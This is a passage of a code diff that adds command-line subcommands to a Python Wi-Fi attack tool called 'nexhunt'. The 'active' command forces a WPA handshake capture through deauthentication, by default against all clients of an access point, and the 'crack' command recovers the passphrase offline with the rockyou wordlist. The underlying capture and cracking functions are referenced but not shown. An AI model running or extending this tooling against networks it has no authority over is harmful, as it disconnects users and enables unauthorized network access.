+              % (a["ssid"][:20], a["channel"], a["signal"], a["enc"], n, a["bssid"]))
+    print("\n%d APs on 2.4GHz. Park a phone on a busy channel: nexhunt passive <ch>"
+          % len(aps))
+    return 0
+
+
+def cli_active(args):
+    """`nexhunt active <channel> <bssid> [client]` — deauth-forced capture."""
+    _apply_phone_timezone()
+    if len(args) < 2:
+        print("usage: nexhunt active <channel> <bssid> [client-mac]"); return 2
+    ch = _cli_channel(args[:1])
+    if ch is None:
+        return 2
+    atexit.register(on_exit)
+    ap = {"bssid": args[1], "channel": ch, "ssid": args[1]}
+    path = capture_handshake(ap, args[2] if len(args) > 2 else BROADCAST)
+    print("[+] saved %s" % path if path else "[!] no handshake captured")
+    return 0 if path else 1
+
+
+def cli_crack(args):
+    """`nexhunt crack <pcap> [wordlist]` — recover a passphrase (offline)."""
+    if not args:
+        print("usage: nexhunt crack <pcap> [wordlist]"); return 2
+    wl = args[1] if len(args) > 1 else "/usr/share/wordlists/rockyou.txt"
+    key = crack(args[0], wl)
+    print("\n[+] KEY: %s" % key if key else "\n[!] passphrase not in wordlist")
+    return 0 if key else 1
+
+
 if __name__ == "__main__":
     arg = sys.argv[1] if len(sys.argv) > 1 else ""
-    if arg in ("--help", "-h"):
+    if arg == "passive":
+        try:
+            sys.exit(cli_passive(sys.argv[2:]))
+        except KeyboardInterrupt:
+            sys.exit(0)   # passive_capture already stopped + atexit restores
+    elif arg == "scan":
+        sys.exit(cli_scan(sys.argv[2:]))
+    elif arg == "active":
+        try:
+            sys.exit(cli_active(sys.argv[2:]))
+        except KeyboardInterrupt:
+            sys.exit(0)
+    elif arg == "crack":
+        try:
+            sys.exit(cli_crack(sys.argv[2:]))
+        except KeyboardInterrupt:
+            sys.exit(130)
+    elif arg in ("--help", "-h"):
         print(USAGE)
     elif arg in ("--version", "-V"):
         print("nexhunt %s" % VERSION)
     elif arg == "--selftest":
         selftest()
+    elif arg == "--json":
+        try:
+            sys.exit(json_mode(sys.argv[2:]))
+        except KeyboardInterrupt:
+            sys.exit(130)
     else:
         try:
             main()
